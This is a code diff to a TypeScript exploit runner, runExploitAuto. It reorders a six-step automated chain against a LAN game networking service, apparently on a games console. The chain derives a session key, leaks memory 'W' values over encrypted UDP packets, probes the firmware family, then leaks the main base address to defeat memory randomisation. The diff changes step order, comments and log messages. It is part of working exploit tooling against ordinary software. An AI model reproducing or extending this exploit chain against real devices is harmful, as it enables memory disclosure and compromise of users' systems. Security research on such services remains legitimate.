@@ -5,11 +5,11 @@
  * Order (fail-closed):
  *  [0/6] preflight: auto constraints + clean-return display plan, no network
  *  [1/6] shared K_pia derivation (UDP :30000 type-0 query) + piaTickMs wait
- *  [2/6] post-K_pia plaintext type-1 type-3 0x4400 probe (family hint;
- *        v3 reply routes to the v3 L-5 leak below, silence keeps Chain A;
- *        live v3.0.5 can be silent here)
- *  [3/6] universal encrypted type-2 type-3 0x4400 W leak (works on v3.0.5
- *        and v4.0.x after K_pia)
+ *  [2/6] universal encrypted type-2 type-3 0x4400 W leak (works on v3.0.5
+ *        and v4.0.x after K_pia; retries while the host responder warms up)
+ *  [3/6] post-K_pia plaintext type-1 type-3 0x4400 probe (family hint;
+ *        runs after W so the responder is live; v3 reply routes to the v3
+ *        L-5 leak below, silence keeps Chain A; live v3.0.5 can be silent)
  *  [4/6] branch on probe hint:
  *        probe reply (v3 hint): reserve --port-a (echo source A) and --port-b
  *          (source B), then leakV304MainBase with V305_PROFILE (L-5 fill
@@ -267,35 +267,37 @@ export async function runExploitAuto(
     logger.debug(`[1/6] Waiting ${options.piaTickMs} ms for Pia worker tick to install derived K_pia...`);
     await deps.delay(options.piaTickMs);
 
-    // [2/6] Post-K_pia plaintext probe: family hint. A v3 reply routes to the
-    // v3 L-5 fill/direct-echo leak after W; silence keeps universal Chain A.
+    // [2/6] Universal post-K_pia encrypted type-2 type-3 W leak. This also
+    // confirms the LAN Play host type-3 responder is live before probing.
+    logger.info(`[2/6] Leaking LAN type-3 W values via encrypted type-2 0x4400 on :${options.piaPort}...`);
+    const w = await deps.leakType3W(options, kPia, logger, "[2/6]");
+
+    // [3/6] Post-W plaintext probe: family hint with the type-3 responder
+    // already confirmed active. A v3 reply routes to the v3 L-5
+    // fill/direct-echo leak; silence keeps universal Chain A.
     logger.info(
-      `[2/6] Probing plaintext Pia type-1 type-3 0x4400 request (ports 0xc000..0xc003, flags 0x01, 4x 0x4c) ` +
+      `[3/6] Probing plaintext Pia type-1 type-3 0x4400 request (ports 0xc000..0xc003, flags 0x01, 4x 0x4c) ` +
         `to ${options.targetHost}:${options.piaPort} from ${options.sourceIp}:ephemeral ` +
         `(${options.probeAttempts} attempt(s) x ${options.probeTimeoutMs} ms; post-K_pia hint, not a gate)...`
     );
-    const probe = await deps.probePlaintextType3(options, logger, "[2/6]");
+    const probe = await deps.probePlaintextType3(options, logger, "[3/6]");
     let probeEvidence: string;
     if (probe.reply) {
       probeEvidence =
         `probe reply type=${probe.type ?? "?"} from ${probe.source ?? "?"} len=0x${(probe.length ?? 0).toString(16)} ` +
         `on attempt ${probe.attempts}`;
       logger.info(
-        `[2/6] Probe reply from ${probe.source ?? "?"} len=0x${(probe.length ?? 0).toString(16)} ` +
+        `[3/6] Probe reply from ${probe.source ?? "?"} len=0x${(probe.length ?? 0).toString(16)} ` +
           `type=${probe.type ?? "?"} -> family hint=v3 (plaintext type-1 accepted after K_pia); ` +
-          "routing to v3 L-5 fill/direct-echo main-base leak after W (no Chain A)"
+          "routing to v3 L-5 fill/direct-echo main-base leak (no Chain A)"
       );
     } else {
       probeEvidence = `probe silent after ${probe.attempts}x${probe.timeoutMs} ms`;
       logger.info(
-        `[2/6] Probe: no valid Pia reply after ${probe.attempts}x${probe.timeoutMs} ms -> family hint=v4 candidate ` +
+        `[3/6] Probe: no valid Pia reply after ${probe.attempts}x${probe.timeoutMs} ms -> family hint=v4 candidate ` +
           "(probe is not authoritative: v3.0.5 can be silent here; final selection uses Chain A leak vptr low12)"
       );
     }
-
-    // [3/6] Universal post-K_pia encrypted type-2 type-3 W leak.
-    logger.info(`[3/6] Leaking LAN type-3 W values via encrypted type-2 0x4400 on :${options.piaPort}...`);
-    const w = await deps.leakType3W(options, kPia, logger, "[3/6]");
 
     // [4/6] Family routing after the shared W leak:
     //   probe reply (v3 hint): L-5 fill/direct-echo main-base leak with
